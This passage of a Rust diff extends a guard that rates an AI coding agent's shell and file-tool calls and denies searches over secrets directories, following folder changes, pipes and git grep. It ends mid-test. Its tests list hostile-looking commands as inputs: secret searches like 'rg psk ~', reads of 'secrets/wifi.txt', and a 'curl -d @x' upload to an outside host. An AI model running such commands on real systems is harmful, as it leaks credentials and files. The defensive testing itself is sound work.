@@ -616,8 +616,38 @@ pub fn assess_in(env: &Env, tool: &str, input: &Value, declared_risk: Option<&st
     assess_at(env, None, tool, input, declared_risk)
 }
 
+/// A working directory the thinker reported, if it can be one: an absolute path without control
+/// characters. Whether it exists is not asked: the value only ever tightens ([`assess_reported`]).
+pub fn reported_cwd(cwd: Option<String>) -> Option<String> {
+    cwd.filter(|c| c.starts_with('/') && c.len() <= 4096 && !c.chars().any(char::is_control))
+}
+
+/// [`assess_in`] for a call whose working directory the thinker reported (addendum 8f). The
+/// value is not trusted: the call is judged without it and with it, and the stricter verdict
+/// holds. So a wrong directory never allows more than an unknown one, and a relative search
+/// keeps running shielded wherever it is said to start.
+pub fn assess_reported(
+    env: &Env,
+    cwd: Option<&str>,
+    tool: &str,
+    input: &Value,
+    declared_risk: Option<&str>,
+) -> Assessment {
+    let unknown = assess_in(env, tool, input, declared_risk);
+    let Some(cwd) = cwd else {
+        return unknown;
+    };
+    let there = assess_at(env, Some(cwd), tool, input, declared_risk);
+    let strictness = |a: &Assessment| (a.risk, a.rewritten.is_some());
+    if strictness(&there) > strictness(&unknown) {
+        there
+    } else {
+        unknown
+    }
+}
+
 /// [`assess_in`] with the working directory of the call, if known (the hook gets it from
-/// Claude Code): relative paths are resolved against it.
+/// Claude Code, the core from the thinker): relative paths are resolved against it.
 pub fn assess_at(
     env: &Env,
     cwd: Option<&str>,
@@ -986,7 +1016,7 @@ Nimm in Bash `fd -e png . ~` oder `find ~ -name '*.png'`; das läuft abgeschirmt
 
 /// Checks that depend on the tool: work through a directory tree that holds a secrets directory.
 /// `reads`: the whole call only reads (its risk class is `read`). `cwd`: the working directory
-/// of the call, if known (the hook gets it from Claude Code).
+/// of the call, if known.
 fn tool_hit(env: &Env, cwd: Option<&str>, tool: &str, input: &Value, reads: bool) -> ToolVerdict {
     let mut v = ToolVerdict::default();
     let field = |k: &str| input.get(k).and_then(Value::as_str).map(normalize);
@@ -1019,15 +1049,23 @@ fn tool_hit(env: &Env, cwd: Option<&str>, tool: &str, input: &Value, reads: bool
                     (segs, worst)
                 }
             };
-            let mut here: Option<String> = cwd.map(str::to_string);
+            let mut folder = Folder::at(cwd);
             for seg in &segs {
                 let segment = seg.text.as_str();
+                let here = folder.here.path.clone();
+                // `ps aux | rg foo` searches what it gets, not the working directory
+                let input_only = searches_its_input(env, here.as_deref(), seg);
                 let search = everywhere
                     .or_else(|| is_recursive_segment(segment).then(|| search_kind(segment)));
                 if matches!(search, Some(Search::Names | Search::Content)) {
                     let program = segment_program(segment);
                     for root in search_roots(segment) {
-                        match resolve(env, here.as_deref(), &root) {
+                        let place = match resolve(env, here.as_deref(), &root) {
+                            Res::Relative if folder.here.lost => Res::Opaque(LOST_FOLDER),
+                            place => place,
+                        };
+                        match place {
+                            Res::Path(_) if input_only => {}
                             // `cd ~/projects && rg x`: the implicit `.` is a target too
                             Res::Path(p) => targets.push((p, search)),
                             // phase B: a search starting in the unknown working directory
@@ -1073,7 +1111,12 @@ fn tool_hit(env: &Env, cwd: Option<&str>, tool: &str, input: &Value, reads: bool
                             Res::Path(p) => p,
                             _ => t.to_string(),
                         };
-                        targets.push((target, search));
+                        // the pattern of a filter (`ps aux | rg .`) is no path
+                        let pattern = input_only
+                            && seg.input == Input::Pipe
+                            && !segment.contains(['<', '>'])
+                            && resolve(env, None, t) == Res::Relative;
+                        targets.push((target, search.filter(|_| !pattern)));
                         // the shield's program is not to be replaced
                         if !reads
                             && Some(k) != first
@@ -1096,26 +1139,17 @@ fn tool_hit(env: &Env, cwd: Option<&str>, tool: &str, input: &Value, reads: bool
                     }
                 }
                 // `cd DIR` moves the working directory of what follows
-                if segment_program(segment) == "cd" {
-                    let to = words.get(1).copied();
-                    here = match to {
-                        None => Some(env.home.clone()),
-                        Some(d) => match resolve(env, here.as_deref(), d) {
-                            Res::Path(p) => Some(p),
-                            _ => None,
-                        },
-                    };
-                }
+                folder.follow(env, segment);
             }
         }
         "Grep" => {
-            if let Some(p) = field("path") {
-                let p = match field("glob") {
-                    Some(g) if g.contains("**") => format!("{p}/{g}"),
-                    _ => p,
-                };
-                targets.push((p, Some(Search::Content)));
-            }
+            // without a path it searches the working directory
+            let p = field("path").unwrap_or_else(|| ".".into());
+            let p = match field("glob") {
+                Some(g) if g.contains("**") => format!("{p}/{g}"),
+                _ => p,
+            };
+            targets.push((p, Some(Search::Content)));
         }
         "Glob" => {
             if let Some(pattern) = field("pattern") {
@@ -1127,15 +1161,20 @@ fn tool_hit(env: &Env, cwd: Option<&str>, tool: &str, input: &Value, reads: bool
             }
         }
         _ => {
-            if let Some(p) = field("file_path").or_else(|| field("notebook_path"))
-                && !reads
-                && let Res::Path(path) = resolve(env, cwd, &p)
-                && (path == archyctl || follow_links(&path) == follow_links(&archyctl))
-            {
-                v.never = Some(format!(
-                    "denied: never-list, {archyctl} runs the shielded searches; Archy does not \
-                     replace it"
-                ));
+            if let Some(p) = field("file_path").or_else(|| field("notebook_path")) {
+                if !reads
+                    && let Res::Path(path) = resolve(env, cwd, &p)
+                    && (path == archyctl || follow_links(&path) == follow_links(&archyctl))
+                {
+                    v.never = Some(format!(
+                        "denied: never-list, {archyctl} runs the shielded searches; Archy does \
+                         not replace it"
+                    ));
+                }
+                // an absolute path is checked as text; a relative one needs the directory
+                if !p.starts_with('/') {
+                    targets.push((p, None));
+                }
             }
         }
     }
@@ -1225,6 +1264,212 @@ fn tool_hit(env: &Env, cwd: Option<&str>, tool: &str, input: &Value, reads: bool
         }
     }
     v
+}
+
+/// A working directory while a command line is followed.
+#[derive(Debug, Clone, Default)]
+struct Place {
+    /// Absolute, if known.
+    path: Option<String>,
+    /// The command itself went somewhere the guardian cannot follow (`cd "$DIR"`, `pushd +1`):
+    /// a relative search from there is judged like one that starts at a variable.
+    lost: bool,
+}
+
+const LOST_FOLDER: &str = "nach einem Ordnerwechsel, den der Wächter nicht verfolgen kann";
+
+/// The working directory of a command line, moved by `cd`, `pushd` and `popd`.
+#[derive(Debug, Default)]
+struct Folder {
+    here: Place,
+    /// For `cd -`: where the last move came from.
+    before: Option<Place>,
+    stack: Vec<Place>,
+}
+
+impl Folder {
+    fn at(cwd: Option<&str>) -> Self {
+        Self {
+            here: Place {
+                path: cwd.map(str::to_string),
+                lost: false,
+            },
+            ..Self::default()
+        }
+    }
+
+    fn go(&mut self, to: Place) {
+        self.before = Some(std::mem::replace(&mut self.here, to));
+    }
+
+    /// Where `cd dir` leads from here; `physical`: with `-P`, links are followed before `..`.
+    fn place(&self, env: &Env, dir: &str, physical: bool) -> Place {
+        let base = match &self.here.path {
+            Some(p) if physical => Some(follow_links(p)),
+            p => p.clone(),
+        };
+        match resolve(env, base.as_deref(), dir) {
+            Res::Path(p) => Place {
+                path: Some(p),
+                lost: false,
+            },
+            Res::Relative => self.here.clone(),
+            Res::Opaque(_) => Self::nowhere(),
+        }
+    }
+
+    fn nowhere() -> Place {
+        Place {
+            path: None,
+            lost: true,
+        }
+    }
+
+    /// Follow the simple command `segment` (normalized), if it changes the folder.
+    fn follow(&mut self, env: &Env, segment: &str) {
+        // `cd` looks for a relative name somewhere else then
+        if segment.contains("CDPATH") {
+            return self.go(Self::nowhere());
+        }
+        let mut words: Vec<&str> = Vec::new();
+        let mut skip = false;
+        for w in segment.split_whitespace() {
+            if skip {
+                skip = false;
+            } else if w.contains(['>', '<']) {
+                skip = w.ends_with(['>', '<', '&']);
+            } else if !matches!(w, "{" | "}" | "!") {
+                words.push(w.trim_start_matches(['(', '{', '!']));
+            }
+        }
+        // what may stand before the command and leaves it in this shell
+        let mut prefixed = false;
+        let Some(k) = words.iter().position(|w| {
+            let prefix = matches!(
+                *w,
+                "if" | "then"
+                    | "elif"
+                    | "else"
+                    | "do"
+                    | "while"
+                    | "until"
+                    | "time"
+                    | "builtin"
+                    | "command"
+                    | "noglob"
+                    | "nocorrect"
+            );
+            let passed = prefix || w.contains('=') || (prefixed && w.starts_with('-'));
+            prefixed |= prefix;
+            !passed
+        }) else {
+            return;
+        };
+        let mut physical = false;
+        let mut options = true;
+        let mut args: Vec<&str> = Vec::new();
+        let mut odd = false;
+        for w in &words[k + 1..] {
+            if options && *w == "--" {
+                options = false;
+            } else if options && w.len() > 1 && w.starts_with(['-', '+']) {
+                match w.strip_prefix('-') {
+                    Some(f) if f.chars().all(|c| "LPeqs@".contains(c)) => {
+                        physical = f.contains('P');
+                    }
+                    // `pushd -n`, `cd -2`, `popd +1`
+                    _ => odd = true,
+                }
+            } else {
+                args.push(w);
+            }
+        }
+        // a quoted name with a space came apart in the normalized text
+        let dir = args.join(" ");
+        match words[k] {
+            "cd" | "chdir" | "pushd" | "popd" if odd => self.go(Self::nowhere()),
+            "cd" | "chdir" | "pushd" if dir == "-" => {
+                let back = self.before.clone().unwrap_or_else(Self::nowhere);
+                if words[k] == "pushd" {
+                    self.stack.push(self.here.clone());
+                }
+                self.go(back);
+            }
+            "cd" | "chdir" => {
+                let to = if dir.is_empty() { "~" } else { &dir };
+                self.go(self.place(env, to, physical));
+            }
+            "pushd" if dir.is_empty() => {
+                let to = self.stack.pop().unwrap_or_else(Self::nowhere);
+                self.stack.push(self.here.clone());
+                self.go(to);
+            }
+            "pushd" => {
+                self.stack.push(self.here.clone());
+                self.go(self.place(env, &dir, physical));
+            }
+            "popd" => {
+                let to = self.stack.pop().unwrap_or_else(Self::nowhere);
+                self.go(to);
+            }
+            // whatever `eval` does with a `cd` in it
+            "eval"
+                if args
+                    .iter()
+                    .any(|w| matches!(*w, "cd" | "chdir" | "pushd" | "popd")) =>
+            {
+                self.go(Self::nowhere());
+            }
+            _ => {}
+        }
+    }
+}
+
+/// Does this `rg`, `ag` or `ack` without a path search only what it is given (a pipe, a file, a
+/// here document) and not the working directory? Errs on the side of no. They look at what
+/// their standard input is: `rg foo < /dev/null`, `< folder` and `<&-` search the folder after
+/// all, and so do `rg -f -` (the pipe holds the patterns) and `rg --files`.
+fn searches_its_input(env: &Env, here: Option<&str>, seg: &Seg) -> bool {
+    let words: Vec<&str> = without_keywords(&seg.text).split_whitespace().collect();
+    let Some((program, args)) = words.split_first() else {
+        return false;
+    };
+    let program = base_name(program);
+    if !matches!(program, "rg" | "ag" | "ack")
+        || named_roots(&seg.text).is_none_or(|r| !r.is_empty())
+    {
+        return false;
+    }
+    // it only says something about itself
+    if let [one] = args
+        && matches!(*one, "--version" | "-V" | "--help" | "-h")
+    {
+        return program == "rg";
+    }
+    let short = |letters: &[char]| {
+        args.iter()
+            .any(|w| w.starts_with('-') && !w.starts_with("--") && w.contains(letters))
+    };
+    let plain = match program {
+        "rg" => {
+            !short(&['f'])
+                && !args
+                    .iter()
+                    .any(|w| matches!(*w, "--files" | "--file") || w.starts_with("--file="))
+        }
+        _ => !short(&['f', 'g', 'G', 'x']) && !args.iter().any(|w| w.starts_with("--")),
+    };
+    plain
+        && match &seg.input {
+            Input::Pipe => true,
+            // `ack` takes only a pipe
+            Input::Here => program != "ack",
+            Input::File(p) => {
+                program != "ack"
+                    && matches!(resolve(env, here, p), Res::Path(p) if Path::new(&p).is_file())
+            }
+            Input::Inherited | Input::Unknown => false,
+        }
 }
 
 /// Does the absolute `path` reach `dir` (a file if `file`) only through a wildcard: its literal
@@ -1352,10 +1597,46 @@ const WRAPPERS: [&str; 30] = [
     "unbuffer", "strace", "busybox", "builtin", "eval", "sh", "bash", "zsh", "dash", "ksh",
 ];
 
+/// `segment` (normalized) without the shell syntax before its command: `do rg …`, `then rg …`,
+/// `a) rg …`, `f() { rg …`, `repeat 3 rg …`.
+fn without_keywords(segment: &str) -> &str {
+    /// The first word and what follows it.
+    fn next(s: &str) -> Option<(&str, &str)> {
+        let s = s.trim_start();
+        (!s.is_empty()).then(|| s.split_at(s.find(char::is_whitespace).unwrap_or(s.len())))
+    }
+    let mut left = segment.trim_start();
+    while let Some((word, rest)) = next(left) {
+        let word = word.trim_start_matches(['(', '{', '!']);
+        left = match word {
+            "" | "}" | "do" | "then" | "else" | "elif" | "if" | "while" | "until" | "always"
+            | "coproc" => rest,
+            // the name or the number after it belongs to it
+            "function" | "repeat" => next(rest).map_or("", |(_, r)| r),
+            // `case x in a) rg …`, zsh's `for d (a b) rg …`: the command follows the bracket
+            "case" | "for" | "foreach" | "select" => match rest.find(')') {
+                Some(at) => &rest[at + 1..],
+                None => return left,
+            },
+            // `[[ -d x ]] { rg …`
+            "[[" => match rest.find("]]") {
+                Some(at) => &rest[at + 2..],
+                None => return left,
+            },
+            // a pattern of `case`, or `f()`
+            w if w.ends_with(')') && !w.contains(['$', '`', '=']) => rest,
+            _ => return left,
+        }
+        .trim_start();
+    }
+    left
+}
+
 /// The words of a simple command (normalized) that may name the program it runs: the first
 /// word that is no variable assignment, every word after a [`WRAPPERS`] program, and every word
 /// after `-exec`/`-execdir`/`-ok`/`-okdir`/`-x`/`--exec…`.
 fn program_words(segment: &str) -> Vec<&str> {
+    let segment = without_keywords(segment);
     let words: Vec<&str> = segment
         .split_whitespace()
         .map(|w| w.trim_start_matches(['(', '{', '!']))
@@ -1387,7 +1668,27 @@ fn program_words(segment: &str) -> Vec<&str> {
     out
 }
 
+/// The arguments of `git … grep` when it also reads files git does not track (`--no-index`,
+/// `--untracked`, also shortened): then it is a content search over the folder. Without them it
+/// reads only tracked files.
+fn untracked_git_grep(segment: &str) -> Option<Vec<&str>> {
+    if segment_program(segment) != "git" {
+        return None;
+    }
+    let words: Vec<&str> = segment.split_whitespace().collect();
+    let git = words.iter().position(|w| base_name(w) == "git")?;
+    let grep = git + words[git..].iter().position(|w| *w == "grep")?;
+    words[grep..]
+        .iter()
+        .any(|w| w.starts_with("--no-in") || w.starts_with("--unt"))
+        .then(|| words[git + 1..].to_vec())
+}
+
 fn is_recursive_segment(segment: &str) -> bool {
+    let segment = without_keywords(segment);
+    if untracked_git_grep(segment).is_some() {
+        return true;
+    }
     let words: Vec<&str> = tokens(segment).collect();
     let programs = program_words(segment);
     let copies = programs
@@ -1436,7 +1737,7 @@ fn is_recursive_segment(segment: &str) -> bool {
 /// The program a simple command runs: the first word that is no variable assignment, no
 /// option and no wrapper like `env`, `nice`, `time` (`sudo` and `doas` count as the program).
 fn segment_program(segment: &str) -> &str {
-    segment
+    without_keywords(segment)
         .split_whitespace()
         .map(|w| w.trim_start_matches(['(', '{', '!']))
         .filter(|w| !w.is_empty())
@@ -1486,6 +1787,7 @@ fn search_kind(segment: &str) -> Search {
         "grep" | "egrep" | "fgrep" | "zgrep" | "rg" | "ag" | "ack" | "ugrep" | "ug" => {
             Search::Content
         }
+        "git" if untracked_git_grep(segment).is_some() => Search::Content,
         _ => Search::Other,
     }
 }
@@ -1600,6 +1902,15 @@ fn listing_value_options(program: &str) -> &'static [&'static str] {
 /// working directory) if it names none. Redirections are no paths. Empty for anything that is
 /// no search.
 fn search_roots(segment: &str) -> Vec<String> {
+    match named_roots(segment) {
+        Some(roots) if roots.is_empty() => vec![".".into()],
+        roots => roots.unwrap_or_default(),
+    }
+}
+
+/// The paths a recursive search names ([`search_roots`]); `None` for anything that is no search.
+fn named_roots(segment: &str) -> Option<Vec<String>> {
+    let segment = without_keywords(segment);
     let program = segment_program(segment);
     let mut words: Vec<&str> = Vec::new();
     let mut skip = false;
@@ -1615,12 +1926,9 @@ fn search_roots(segment: &str) -> Vec<String> {
         }
         words.push(w);
     }
-    let Some(start) = words
+    let start = words
         .iter()
-        .position(|w| base_name(w.trim_start_matches(['(', '{', '!'])) == program)
-    else {
-        return Vec::new();
-    };
+        .position(|w| base_name(w.trim_start_matches(['(', '{', '!'])) == program)?;
     let args = &words[start + 1..];
     let mut roots: Vec<String> = Vec::new();
     match program {
@@ -1684,12 +1992,28 @@ fn search_roots(segment: &str) -> Vec<String> {
                 }
             }
         }
-        _ => return Vec::new(),
+        "git" => {
+            let args = untracked_git_grep(segment)?;
+            // every `-C` counts from the one before
+            let mut dir = String::new();
+            for (k, _) in args.iter().enumerate().filter(|(_, w)| **w == "-C") {
+                match args.get(k + 1) {
+                    // `git grep -C 3`: lines of context
+                    Some(d) if args[..k].contains(&"grep") || d.is_empty() => {}
+                    Some(d) if dir.is_empty() || d.starts_with(['/', '~', '$']) => {
+                        dir = d.to_string();
+                    }
+                    Some(d) => dir = format!("{dir}/{d}"),
+                    None => {}
+                }
+            }
+            if !dir.is_empty() {
+                roots.push(dir);
+            }
+        }
+        _ => return None,
     }
-    if roots.is_empty() {
-        roots.push(".".into());
-    }
-    roots
+    Some(roots)
 }
 
 /// Programs a list of file names may be piped into without being opened: they only count,
@@ -2125,6 +2449,46 @@ struct Seg {
     text: String,
     /// It reads the output of the command before through a pipe.
     piped: bool,
+    /// Where its standard input comes from.
+    input: Input,
+}
+
+/// The standard input of a simple command, as far as the line says it for sure.
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+enum Input {
+    /// Nothing said: that of the shell.
+    #[default]
+    Inherited,
+    Pipe,
+    /// `<<EOF` or `<<< text`.
+    Here,
+    /// `< file`, a plain word.
+    File(String),
+    /// Anything else (`<&3`, `<(…)`, `< "$X"`, several).
+    Unknown,
+}
+
+impl Input {
+    /// The redirection that starts with the unquoted `<` at the start of `rest`; `word`: what
+    /// stands right before it.
+    fn redirected(word: &str, rest: &[char]) -> Self {
+        if !(word.is_empty() || word == "0") {
+            return Self::Unknown; // `3< file`, `{fd}< file`; `rg foo<file` is rare
+        }
+        if rest.get(1) == Some(&'<') {
+            return Self::Here;
+        }
+        let target: String = rest[1..]
+            .iter()
+            .skip_while(|c| matches!(c, ' ' | '\t'))
+            .take_while(|c| !c.is_whitespace() && !matches!(c, ';' | '|'))
+            .collect();
+        let odd = |c: char| c.is_control() || "&<>()'\"\\$`{}*?[]#!".contains(c);
+        if target.is_empty() || target.contains(odd) {
+            return Self::Unknown;
+        }
+        Self::File(target)
+    }
 }
 
 /// Split a shell line into simple commands at the operators the shell sees: unquoted `|`,
@@ -2139,6 +2503,9 @@ fn split_segments(cmd: &str) -> Option<Vec<Seg>> {
         in_word: bool,
         braces: bool,
         piped: bool,
+        input: Input,
+        /// Where the simple command starts in the line.
+        start: usize,
     }
     impl State {
         fn end_word(&mut self) {
@@ -2159,16 +2526,29 @@ fn split_segments(cmd: &str) -> Option<Vec<Seg>> {
             self.in_word = false;
             self.braces = false;
         }
-        fn end_seg(&mut self, next_piped: bool) {
+        /// `line[self.start..end]` is the simple command as written, the next starts at `next`.
+        fn end_seg(&mut self, line: &[char], end: usize, next: usize, next_piped: bool) {
             self.end_word();
+            let written = &line[self.start.min(end)..end];
+            let input = match std::mem::take(&mut self.input) {
+                // a comment or quotes read differently by the shell may end at a line break
+                _ if written.contains(&'\n') => Input::Unknown,
+                Input::Inherited if self.piped => Input::Pipe,
+                Input::Inherited => Input::Inherited,
+                // the redirection may stand in a comment, or come on top of a pipe
+                _ if self.piped || written.contains(&'#') => Input::Unknown,
+                input => input,
+            };
             if !self.cur.trim().is_empty() {
                 self.segs.push(Seg {
                     text: normalize(&self.cur),
                     piped: self.piped,
+                    input,
                 });
             }
             self.cur.clear();
             self.piped = next_piped;
+            self.start = next;
         }
         fn push(&mut self, ch: char) {
             self.word.push(ch);
@@ -2183,7 +2563,11 @@ fn split_segments(cmd: &str) -> Option<Vec<Seg>> {
         in_word: false,
         braces: false,
         piped: false,
+        input: Input::Inherited,
+        start: 0,
     };
+    // the last unquoted `<`
+    let mut less: Option<usize> = None;
     let mut i = 0;
     while i < c.len() {
         let ch = c[i];
@@ -2239,21 +2623,38 @@ fn split_segments(cmd: &str) -> Option<Vec<Seg>> {
                     Some('&') => (2, true),
                     _ => (1, true),
                 };
-                s.end_seg(piped);
+                s.end_seg(&c, i, i + len, piped);
                 i += len;
                 continue;
             }
             '$' if next == Some('(') => {
-                s.end_seg(false);
+                s.end_seg(&c, i, i + 2, false);
                 i += 2;
                 continue;
             }
-            '\n' | ';' | '&' | '(' | ')' | '`' => s.end_seg(false),
+            '\n' | ';' | '&' | '(' | ')' | '`' => s.end_seg(&c, i, i + 1, false),
+            '<' => {
+                // the second and third of `<<<` belong to the first
+                if i == 0 || less != Some(i - 1) {
+                    s.input = match s.input {
+                        Input::Inherited => Input::redirected(&s.word, &c[i..]),
+                        _ => Input::Unknown,
+                    };
+                }
+                less = Some(i);
+                s.push(ch);
+            }
+            '>' => {
+                if s.word == "0" {
+                    s.input = Input::Unknown;
+                }
+                s.push(ch);
+            }
             _ => s.push(ch),
         }
         i += 1;
     }
-    s.end_seg(false);
+    s.end_seg(&c, c.len(), c.len(), false);
     Some(s.segs)
 }
 
@@ -2267,6 +2668,7 @@ fn naive_segments(cmd: &str) -> Vec<Seg> {
         .map(|s| Seg {
             text: s.to_string(),
             piped: false,
+            input: Input::Unknown,
         })
         .collect()
 }
@@ -3578,6 +3980,45 @@ mod tests {
         }
     }
 
+    /// A search does not hide behind the shell's own words.
+    #[test]
+    fn searches_in_loops_and_branches_are_judged() {
+        for cmd in [
+            "for i in 1; do rg psk /home/emma; done",
+            "for i in 1; do rg psk ~; done",
+            "for i in 1\ndo\n  rg psk ~\ndone",
+            "if true; then rg psk ~; fi",
+            "if false; then :; else rg psk ~; fi",
+            "if rg psk ~; then echo ja; fi",
+            "while rg psk ~; do sleep 1; done",
+            "until ! rg psk ~; do sleep 1; done",
+            "! rg psk ~ | less",
+            "{ rg psk ~; }",
+            "case a in a) rg psk ~;; esac",
+            "case a in\n  a) rg psk ~;;\nesac",
+            "f() { rg psk ~; }; f",
+            "function f { rg psk ~; }; f",
+            "for i (1 2) rg psk ~",
+            "repeat 2 rg psk ~",
+            "for i in 1; do sudo rg psk ~; done",
+            "for i in 1; do tar cf /tmp/a.tar ~; done",
+        ] {
+            sdenied(cmd);
+            denied(cmd);
+        }
+        for cmd in [
+            "for i in 1 2; do rg foo ~/Bilder; done",
+            "for f in a b; do echo $f; done",
+            "for f in *.rs; do grep -n foo $f; done",
+            "if rg -q foo ~/Bilder; then echo ja; fi",
+            "for f in a b; do cat $f | rg foo; done",
+            "case a in a) ls ~/Bilder;; esac",
+            "git log --grep 'do rg'",
+        ] {
+            plain(cmd);
+        }
+    }
+
     #[test]
     fn unknown_places_need_the_shield_for_contents() {
         // a search starting at a place the text does not tell (a variable, a way through
@@ -3825,15 +4266,18 @@ mod tests {
             Some(vec![
                 Seg {
                     text: "grep -rE a|b ~".into(),
-                    piped: false
+                    piped: false,
+                    input: Input::Inherited,
                 },
                 Seg {
                     text: "head -3".into(),
-                    piped: true
+                    piped: true,
+                    input: Input::Pipe,
                 },
                 Seg {
                     text: "ls".into(),
-                    piped: false
+                    piped: false,
+                    input: Input::Inherited,
                 },
             ])
         );
@@ -3997,6 +4441,221 @@ mod tests {
         // a known place that is no secrets parent: a line the shield cannot take is not denied
         let v = at(&s, "/home/emma/Bilder", "rg -l a src | xargs sed -i s/a/b/");
         assert!(ok(&v), "{}", v.reason);
+    }
+
+    #[test]
+    fn relative_file_tools_and_a_grep_without_a_path_use_the_directory() {
+        let repo = "/home/emma/projects/playgrounds/archentic";
+        let e = shield_env();
+        let at = |cwd: Option<&str>, tool: &str, input: Value| {
+            assess_at(&e, cwd, tool, &input, None).risk
+        };
+        let grep = json!({"pattern": "psk"});
+        assert_eq!(at(Some(repo), "Grep", grep.clone()), Risk::Never);
+        assert_eq!(
+            at(Some("/home/emma/Bilder"), "Grep", grep.clone()),
+            Risk::Read
+        );
+        assert_eq!(at(None, "Grep", grep), Risk::Read);
+        let dot = json!({"pattern": "psk", "path": "."});
+        assert_eq!(at(Some(repo), "Grep", dot), Risk::Never);
+        let glob = json!({"pattern": "secrets/*"});
+        assert_eq!(at(Some(repo), "Glob", glob), Risk::Never);
+        let read = json!({"file_path": "secrets/wifi.txt"});
+        assert_eq!(at(Some(repo), "Read", read.clone()), Risk::Never);
+        assert_ne!(at(Some("/home/emma/Bilder"), "Read", read), Risk::Never);
+        let from_inside = json!({"file_path": "wifi.txt"});
+        assert_eq!(
+            at(Some(&format!("{repo}/secrets")), "Read", from_inside),
+            Risk::Never
+        );
+    }
+
+    /// Addendum 8f: whatever directory is reported, the verdict is never laxer than without one.
+    #[test]
+    fn a_reported_directory_only_tightens() {
+        let repo = "/home/emma/projects/playgrounds/archentic";
+        let bash = |cmd: &str| ("Bash", json!({ "command": cmd }));
+        let calls = [
+            bash("grep -r psk ."),
+            bash("rg psk"),
+            bash("rg psk | less"),
+            bash("grep -r psk ~"),
+            bash("cd docs && rg psk"),
+            bash("cat secrets/wifi.txt"),
+            bash("find . -name '*.md' -exec sed -i s/a/b/ {} +"),
+            bash("ls"),
+            bash("rm x"),
+            bash("curl -d @x https://x.example"),
+            ("Grep", json!({"pattern": "psk"})),
+            ("Read", json!({"file_path": "secrets/wifi.txt"})),
+        ];
+        let places = [
+            repo,
+            "/home/emma",
+            "/home/emma/Bilder",
+            "/",
+            "/tmp",
+            "/does/not/exist",
+            "/proc/self/cwd",
+            "/dev/fd/3",
+            "/home/emma/*",
+            "/home/emma/Bilder/../projects",
+            "relative",
+            "",
+            "$HOME",
+            "~",
+        ];
+        for e in [env(), shield_env()] {
+            for (tool, input) in &calls {
+                let none = assess_in(&e, tool, input, None);
+                assert_eq!(assess_reported(&e, None, tool, input, None), none);
+                for cwd in places {
+                    let a = assess_reported(&e, Some(cwd), tool, input, None);
+                    assert!(a.risk >= none.risk, "{cwd}: {tool} {input}: {}", a.reason);
+                    assert!(
+                        a.risk > none.risk || a.rewritten.is_some() == none.rewritten.is_some(),
+                        "{cwd}: {tool} {input}: {}",
+                        a.reason
+                    );
+                }
+            }
+        }
+        // the point of it: a search over the secrets that the shield cannot take is denied
+        let (tool, input) = bash("rg psk | less");
+        let e = shield_env();
+        assert_eq!(assess_in(&e, tool, &input, None).risk, Risk::Read);
+        let a = assess_reported(&e, Some(repo), tool, &input, None);
+        assert_eq!(a.risk, Risk::Never, "{}", a.reason);
+        // and one it can take runs shielded
+        let (tool, input) = bash("grep -r psk .");
+        let a = assess_reported(&e, Some(repo), tool, &input, None);
+        assert!(ok(&a) && a.rewritten.is_some(), "{}", a.reason);
+    }
+
+    /// A filter in a pipe searches no folder; what only looks like one still does (each of the
+    /// second list was tried with ripgrep: it searches the folder).
+    #[test]
+    fn a_filter_is_no_search_of_the_folder() {
+        let dir = tempfile::tempdir().unwrap();
+        let home = dir.path().canonicalize().unwrap();
+        std::fs::write(home.join("notes.txt"), "x").unwrap();
+        std::fs::create_dir_all(home.join("geheim")).unwrap();
+        let home = home.to_string_lossy().into_owned();
+        let at = |shield: bool, cmd: &str| {
+            let e = Env {
+                home: home.clone(),
+                secret_dirs: vec![format!("{home}/geheim")],
+                shield: shield.then(|| crate::shield::prefix(&home)),
+                ..Env::default()
+            };
+            assess_reported(&e, Some(&home), "Bash", &json!({ "command": cmd }), None)
+        };
+        for shield in [true, false] {
+            for cmd in [
+                "ps aux | rg firefox",
+                "journalctl -b | rg -i error",
+                "systemctl list-units | rg ssh | head",
+                "df -h | rg nvme",
+                "git log | rg '#12'",
+                "pacman -Q | rg -v '^lib' 2>/dev/null",
+                "cat notes.txt | rg x",
+                "ps aux | rg .",
+                "rg foo < notes.txt",
+                "rg foo <<< text",
+                "rg --version",
+            ] {
+                let a = at(shield, cmd);
+                assert_eq!(a.risk, Risk::Read, "{cmd}: {}", a.reason);
+            }
+            for cmd in ["python3 -c 'print(1)' | rg 1", "ps aux | ack firefox"] {
+                let a = at(shield, cmd);
+                assert_eq!(a.risk, Risk::Change, "{cmd}: {}", a.reason);
+            }
+            for cmd in [
+                "rg foo | less",
+                "echo x | rg foo . | less",
+                "echo x | rg foo .. | less",
+                "echo x | rg foo < /dev/null | less",
+                "echo x | rg -f - | less",
+                "echo x | rg -nf - | less",
+                "echo x | rg --files | less",
+                "echo x | ack -f | less",
+                "echo x | grep -r foo | less",
+                "echo x | rg '<y' .. | less",
+                "rg foo < /dev/null | less",
+                "rg foo < . | less",
+                "rg foo <&- | less",
+                "rg foo 3< notes.txt | less",
+                "rg '<<x' | less",
+                "rg foo #< notes.txt\nls | less",
+                "echo x # |\\\nrg foo | less",
+                "echo x; rg foo | less",
+                "echo x | rg foo geheim/a",
+            ] {
+                let a = at(shield, cmd);
+                assert_eq!(a.risk, Risk::Never, "{cmd}: {}", a.reason);
+            }
+        }
+    }
+
+    #[test]
+    fn every_kind_of_folder_change_is_followed() {
+        let repo = "/home/emma/projects/playgrounds/archentic";
+        let docs = format!("{repo}/docs");
+        let at = |cwd: Option<&str>, cmd: &str| {
+            let input = json!({ "command": cmd });
+            assess_reported(&shield_env(), cwd, "Bash", &input, None)
+        };
+        for change in [
+            "cd .. &&",
+            "cd -P .. &&",
+            "cd -- .. &&",
+            "cd -L -- .. 2>/dev/null &&",
+            "pushd .. &&",
+            "pushd .. >/dev/null;",
+            "builtin cd ..;",
+            "command cd ..;",
+            "{ cd ..; };",
+            "if cd ..; then ls; fi;",
+            "cd .. && cd /tmp && cd - &&",
+            "cd .. && pushd /tmp && popd &&",
+            // not to be followed
+            "cd \"$X\" &&",
+            "cd - &&",
+            "popd;",
+            "pushd +1;",
+            "eval cd ..;",
+            "CDPATH=/home cd emma;",
+        ] {
+            let a = at(Some(&docs), &format!("{change} rg psk | less"));
+            assert_eq!(a.risk, Risk::Never, "{change}: {}", a.reason);
+        }
+        let a = at(Some(&docs), "git -C .. grep --no-index psk | less");
+        assert_eq!(a.risk, Risk::Never, "{}", a.reason);
+        // git reads only what it tracks, and elsewhere there is nothing to protect
+        for cmd in [
+            "git -C .. grep psk | less",
+            "git grep --untracked psk | less",
+            "cd -P /home/emma/Bilder && rg psk | less",
+            "pushd /tmp && rg psk | less",
+            "cd /home/emma/Bilder && cd /tmp && cd - && rg psk | less",
